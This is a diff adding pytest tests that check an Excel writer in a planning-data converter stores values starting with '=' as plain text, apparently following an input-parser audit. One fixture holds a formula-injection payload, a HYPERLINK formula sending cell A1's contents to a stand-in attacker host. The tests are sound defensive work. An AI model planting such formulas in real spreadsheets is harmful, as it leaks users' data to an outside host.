@@ -492,3 +492,55 @@ def test_main_excel_output_default_path(tmp_path):
     # Default excel_file = output_file.with_suffix(".xlsx") = "mycase.xlsx"
     excel_path = tmp_path / "mycase.xlsx"
     assert excel_path.exists(), f"Default Excel path not found: {excel_path}"
+
+
+# ---------------------------------------------------------------------------
+# Formula injection (input-parser audit 2026-11-29)
+# ---------------------------------------------------------------------------
+
+_EVIL_NAME = '=HYPERLINK("http://attacker.invalid/?x="&A1,"click")'
+
+
+def test_build_plp_excel_never_writes_formulas(tmp_path):
+    """Element names / option values starting with '=' stay plain text."""
+    openpyxl = pytest.importorskip("openpyxl")
+    pd = pytest.importorskip("pandas")
+    ts_dir = tmp_path / "out" / "Generator"
+    ts_dir.mkdir(parents=True)
+    pd.DataFrame({"block": [1], "uid:1": [5.0]}).to_parquet(ts_dir / "pmax.parquet")
+    planning = {
+        "options": {"input_directory": "=1+1"},
+        "simulation": {},
+        "system": {
+            "generator_array": [
+                {"uid": 1, "name": _EVIL_NAME, "bus": 1, "pmax": 10.0},
+            ],
+        },
+    }
+    out = tmp_path / "case.xlsx"
+    build_plp_excel(planning, tmp_path / "out", out, {"input_dir": "=2+2"})
+
+    wb = openpyxl.load_workbook(out)
+    for ws in wb:
+        for row in ws.iter_rows():
+            for cell in row:
+                assert cell.data_type != "f", (ws.title, cell.coordinate)
+
+    # igtopt reads the workbook with pandas: the exact text must survive.
+    names = pd.read_excel(out, sheet_name="generator_array")["name"].tolist()
+    assert names == [_EVIL_NAME]
+    ts = pd.read_excel(out, sheet_name="Generator@pmax")
+    assert _EVIL_NAME in ts.columns
+
+
+def test_put_keeps_non_formula_values(tmp_path):
+    """Numbers and ordinary text are written unchanged."""
+    openpyxl = pytest.importorskip("openpyxl")
+    from plp2gtopt.excel_writer import _put  # pylint: disable=import-outside-toplevel
+
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    assert _put(ws, 1, 1, 3.5).data_type == "n"
+    assert _put(ws, 1, 2, "LAJA").data_type == "s"
+    assert _put(ws, 1, 3, "=A1").data_type == "s"
+    assert ws.cell(row=1, column=3).value == "=A1"
